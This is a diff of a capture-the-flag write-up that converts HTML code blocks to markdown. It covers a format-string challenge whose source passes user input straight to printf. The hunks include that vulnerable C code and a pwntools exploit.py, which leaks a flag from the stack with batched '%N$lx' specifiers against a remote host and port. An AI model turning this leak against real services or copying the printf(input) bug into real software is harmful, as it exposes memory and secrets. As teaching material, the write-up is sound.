@@ -25,19 +25,19 @@ checksec:
 
 The handout includes the source (`chall.c`), which is short enough to quote:
 
-<div class="code">
-<pre><code><span class="k">int</span> main(<span class="k">void</span>) {
-    <span class="k">char</span> flag[<span class="n">128</span>], input[<span class="n">128</span>];
-    setbuf(stdout, <span class="k">NULL</span>);
-    fgets(flag, <span class="k">sizeof</span>(flag), fopen(<span class="s">"/flag.txt"</span>, <span class="s">"r"</span>));
-<!-- -->
-    <span class="k">for</span> (<span class="k">int</span> i = <span class="n">0</span>; i &lt; <span class="n">16</span>; i++) {
-        printf(<span class="s">"&gt; "</span>);
-        <span class="k">if</span> (!fgets(input, <span class="k">sizeof</span>(input), stdin)) break;
+```c
+int main(void) {
+    char flag[128], input[128];
+    setbuf(stdout, NULL);
+    fgets(flag, sizeof(flag), fopen("/flag.txt", "r"));
+
+    for (int i = 0; i < 16; i++) {
+        printf("> ");
+        if (!fgets(input, sizeof(input), stdin)) break;
         printf(input);
     }
-}</code></pre>
-</div>
+}
+```
 
 Two things matter:
 
@@ -54,12 +54,12 @@ Binary protections (`PIE`, `NX`, `Full RELRO`, canary) are irrelevant here: the 
 
 Measured layout with a local marker:
 
-<div class="code">
-<pre><code>arg 22 -&gt; "NVR{LOCA"     (bytes 0..7)
-arg 23 -&gt; "L_MARKER"
-arg 24 -&gt; "..."          (8 bytes at a time)
-...</code></pre>
-</div>
+```text
+arg 22 -> "NVR{LOCA"     (bytes 0..7)
+arg 23 -> "L_MARKER"
+arg 24 -> "..."          (8 bytes at a time)
+...
+```
 
 The interesting subtlety is that args 1-3 sometimes contain the *tail* of the string (leftovers from the `fgets`/`strcspn` internals), so a naive `%p` scan can suggest the flag starts at arg 1. Checking the byte content is what shows the real start is arg 22.
 
@@ -73,60 +73,59 @@ For each line, parse the hex values, pack each as 8 little-endian bytes, append,
 
 Run `python3 exploit.py <host> <port> REMOTE` (add `GDB` for a debugger session):
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">import</span> sys
-<span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], int(sys.argv[<span class="n">2</span>]), *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+import sys
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], int(sys.argv[2]), *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./x/echo-chamber/echo-chamber'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'info'</span>   <span class="c"># 'debug' for packet tracing</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logpie(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<!-- -->
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
-<!-- -->
-flag = b<span class="s">""</span>
+'''.format(**locals())
+
+exe = './x/echo-chamber/echo-chamber'
+elf = context.binary = ELF(exe, checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'info'   # 'debug' for packet tracing
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logpie(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+
+flag = b""
 io = start()
-io.recvuntil(b<span class="s">'&gt; '</span>)
-<!-- -->
-<span class="k">for</span> lo <span class="k">in</span> range(<span class="n">22</span>, <span class="n">82</span>, <span class="n">15</span>):
-    sl(b<span class="s">","</span>.join((<span class="s">"%%%d$lx"</span> % i).encode() <span class="k">for</span> i <span class="k">in</span> range(lo, lo + <span class="n">15</span>)))
-    line = io.recvuntil(b<span class="s">'&gt; '</span>, timeout=<span class="n">3</span>).rsplit(b<span class="s">'&gt; '</span>, <span class="n">1</span>)[<span class="n">0</span>]
-    <span class="k">for</span> chunk <span class="k">in</span> line.split(b<span class="s">","</span>):
-        <span class="k">try</span>:
-            flag += int(chunk.strip(), <span class="n">16</span>).to_bytes(<span class="n">8</span>, <span class="s">"little"</span>)
-        <span class="k">except</span> ValueError:
+io.recvuntil(b'> ')
+
+for lo in range(22, 82, 15):
+    sl(b",".join(("%%%d$lx" % i).encode() for i in range(lo, lo + 15)))
+    line = io.recvuntil(b'> ', timeout=3).rsplit(b'> ', 1)[0]
+    for chunk in line.split(b","):
+        try:
+            flag += int(chunk.strip(), 16).to_bytes(8, "little")
+        except ValueError:
             pass
-    <span class="k">if</span> b<span class="s">"}"</span> <span class="k">in</span> flag:
+    if b"}" in flag:
         break
-<!-- -->
-log.success(<span class="s">"flag = "</span> + flag[: flag.index(b<span class="s">"}"</span>) + <span class="n">1</span>].decode(errors=<span class="s">"replace"</span>))
-<!-- -->
-io.interactive()</code></pre>
-</div>
+
+log.success("flag = " + flag[: flag.index(b"}") + 1].decode(errors="replace"))
+
+io.interactive()
+```
